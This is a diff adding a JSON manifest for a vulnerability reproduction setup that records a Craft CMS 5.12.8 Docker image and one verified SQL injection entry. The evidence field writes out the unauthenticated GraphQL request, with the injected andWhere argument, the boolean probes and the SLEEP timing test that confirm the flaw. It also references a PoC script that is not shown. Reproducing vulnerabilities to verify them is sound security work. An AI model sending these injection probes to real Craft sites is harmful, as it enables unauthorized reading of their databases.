@@ -1,0 +1,41 @@
+{
+  "schema": 1,
+  "software": "Craft CMS",
+  "version": "5.12.8",
+  "image": {
+    "tag": "craftcms:5.12.8",
+    "digest": "sha256:edf6d4f0cd381fe2c613b9204cafce61fe1d1ea2d6fb558405a84be7fe9f44c7",
+    "role": "repro",
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 559923553,
+      "after_bytes": 403716581,
+      "methods": [
+        "multi-stage-composer-builder",
+        "drop-php-gd-and-heif-codecs",
+        "no-install-recommends-same-layer-clean",
+        "shrink-innodb-redo-log-96m-to-8m",
+        "prune-perl-and-redundant-mariadb-tools"
+      ],
+      "verified_digest": "sha256:edf6d4f0cd381fe2c613b9204cafce61fe1d1ea2d6fb558405a84be7fe9f44c7"
+    },
+    "tar_sha256": "ba2182187c0223e1cc31c7a0edbad1a8836808780516a635660fc099cac192c3",
+    "tar_bytes": 420965376
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-163604",
+      "verdict": "PASS",
+      "evidence": "unauthenticated POST /actions/graphql/api (Authorization: Bearer __PUBLIC__, public schema) entries{relatedEntries(relatedToEntries:{a:{andWhere:\"1=0\"}})} -> relatedEntries=[] vs control [3]; andWhere \"1=1\" -> ['3']; DATABASE()='craft' -> ['3'] / false -> []; SLEEP(2) subquery -> 2.05s (baseline 0.19s); same arg inside ... on article_Entry rejected by GraphQL validation (andWhere not defined by EntryRelationCriteriaInput)",
+      "verified_on": "sha256:edf6d4f0cd381fe2c613b9204cafce61fe1d1ea2d6fb558405a84be7fe9f44c7",
+      "verified_at": "2027-01-01T07:15:11Z",
+      "nonce": "RV-c1e19bb2686f99dfc7d5b845",
+      "poc": "poc/cve-2026-163604.py",
+      "pcap": "evidence/CVE-2026-163604.pcap",
+      "pcap_sha256": "d47c44bec4c780044832bae08bd760f6c8ff139129b278d5e0940d6ad1c58870",
+      "pcap_packets": 81,
+      "title": "Craft CMS 5.12.8 GraphQL relatedToEntries 参数未校验导致 andWhere 原始 SQL 注入",
+      "report": "REPORT-CVE-2026-163604.md"
+    }
+  ]
+}
